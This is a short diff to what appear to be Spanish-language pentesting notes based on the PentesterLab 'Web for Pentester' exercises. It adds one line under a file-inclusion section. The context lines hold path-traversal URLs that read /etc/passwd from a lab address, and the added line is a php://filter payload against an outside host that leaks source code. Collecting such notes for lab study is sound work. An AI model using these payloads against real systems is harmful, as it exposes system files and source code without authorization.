@@ -129,6 +129,8 @@ Pruebas extraídas de la web: https://pentesterlab.com/exercises/web_for_pentest
        
      http://172.31.255.111/fileincl/example1.php?page=../../../../etc/passwd
      http://172.31.255.111/fileincl/example1.php?page=../../../../etc/passwd%00
+     http://xqi.cc/index.php?m=php://filter/convert.base64-encode/resource=index
+
 
 ## Command exec
 
